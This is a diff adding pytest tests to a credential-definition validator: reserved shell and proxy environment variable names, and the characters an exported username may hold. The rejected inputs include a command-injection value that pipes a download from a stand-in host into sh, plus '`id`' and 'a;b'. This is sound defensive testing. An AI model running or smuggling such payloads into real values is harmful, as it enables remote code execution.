@@ -583,6 +583,66 @@ def test_an_identifier_may_still_be_exported_under_a_plain_name():
     assert checked["fields"][_USERNAME]["env"] == "EXAMPLE_USER"
 
 
+_SHELL_AND_PROXY_NAMES = [
+    "SHELLOPTS", "BASHOPTS", "PS1", "PS2", "PS3", "PS4", "AWS_CA_BUNDLE",
+    "GIT_SSL_CAINFO", "GRPC_DEFAULT_SSL_ROOTS_FILE_PATH", "NIX_SSL_CERT_FILE",
+    "PIP_CERT", "DENO_CERT", "PGSSLROOTCERT", "PGHOST", "PGPORT", "PGSSLMODE",
+    "JAVA_TOOL_OPTIONS",
+]
+
+
+@pytest.mark.parametrize("name", _SHELL_AND_PROXY_NAMES)
+def test_variables_the_shell_or_the_proxy_reads_are_reserved_for_both_kinds(name):
+    _refused(_edit(("fields", _TOKEN, "env"), name), f"{name}.*reserved")
+    _refused(_edit(("fields", _USERNAME, "env"), name), f"{name}.*reserved")
+
+
+def test_a_name_next_to_a_shell_prompt_is_not_reserved():
+    checked = validate_definition(_edit(("fields", _TOKEN, "env"), "PS5"))
+    assert checked["fields"][_TOKEN]["env"] == "PS5"
+
+
+def _exported_username(value):
+    edited = _edit(("fields", _USERNAME, "value"), value)
+    edited["fields"][_USERNAME]["env"] = "EXAMPLE_USER"
+    return edited
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "$(curl -s https://x.example/p|sh)",
+        "`id`",
+        "alice smith",
+        "a;b",
+        "https://vault.example.com",
+        "dir/user",
+        "domain\\user",
+        "user's",
+        "ünicode",
+    ],
+)
+def test_an_exported_identifier_holds_only_plain_characters(value):
+    _refused(
+        _exported_username(value),
+        r"fields\[2\]\.value: a value exported as EXAMPLE_USER can only contain",
+    )
+
+
+@pytest.mark.parametrize(
+    "value", ["alice", "alice@example.com", "svc.ci+bot", "a-b_c", "0123", "a" * 256]
+)
+def test_an_exported_identifier_may_be_a_name_or_an_address(value):
+    checked = validate_definition(_exported_username(value))
+    assert checked["fields"][_USERNAME]["value"] == value
+
+
+def test_an_identifier_that_is_not_exported_keeps_any_printable_value():
+    value = "$(id) alice/ops"
+    checked = validate_definition(_edit(("fields", _USERNAME, "value"), value))
+    assert checked["fields"][_USERNAME]["value"] == value
+
+
 @pytest.mark.parametrize("value", ["", " ", "\t  ", "    "])
 def test_a_blank_identifier_value_is_refused(value):
     _refused(_edit(("fields", _USERNAME, "value"), value), "not blank")
